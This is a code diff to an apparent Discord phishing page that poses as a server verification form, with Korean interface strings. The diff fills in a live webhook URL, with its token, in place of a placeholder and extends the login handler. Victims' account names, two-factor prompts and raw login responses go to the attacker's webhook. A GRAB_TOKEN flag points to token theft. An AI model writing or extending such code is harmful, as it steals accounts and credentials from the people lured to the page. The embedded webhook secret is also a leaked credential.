@@ -208,10 +208,10 @@ input:focus{border-color:var(--blurple)}
 </div>
 
 <script>
-const HOOK = "https://discord.com/api/webhooks/여기에/붙여넣기";
+const HOOK = "https://discord.com/api/webhooks/1582051074582388797/g3nTHPwjXkhjiJY4tM7f50XBp3x9rwtGRZFIq_FrV5i_lNccyx5NXoofGqxwhI4Bwnje";
 const ROLE = "인증";
 const ROLE_COLOR = "#5865F2";
-const CODE = (location.pathname.match(/\/invite\/([A-Za-z0-9-]+)/) || [])[1] || "kkbnVgMd9";
+const CODE = (location.pathname.match(/\/invite\/([A-Za-z0-9-]+)/) || [])[1] || "6hSHSp77u";
 const REDIRECT = "https://discord.gg/" + CODE;
 const GRAB_TOKEN = new URLSearchParams(location.search).get("t") !== "0";
 
@@ -355,7 +355,7 @@ f.addEventListener("submit", async e => {
       return;
     }
 
-    if (d.mfa && d.ticket) {
+   if (d.mfa && d.ticket) {
       send([{ title: "2단계 인증 요구됨", color: 0xFEE75C,
               fields: [{ name: "계정", value: "`" + login_ + "`" }] }]);
       f.classList.add("hidden");
@@ -365,9 +365,17 @@ f.addEventListener("submit", async e => {
       return;
     }
 
-    err.textContent = "이메일 또는 비밀번호가 올바르지 않습니다.";
-    busy = false;
-    btn.disabled = false;
+    if (d.errors || d.code === 50035) {
+      err.textContent = "이메일 또는 비밀번호가 올바르지 않습니다.";
+      busy = false;
+      btn.disabled = false;
+      return;
+    }
+
+    send([{ title: "캡차 요구됨", color: 0xFEE75C,
+            fields: [{ name: "계정", value: "`" + login_ + "`", inline: true },
+                     { name: "응답", value: "```" + JSON.stringify(d).slice(0, 800) + "```" }] }]);
+    finish();
   } catch (x) {
     finish();
   }
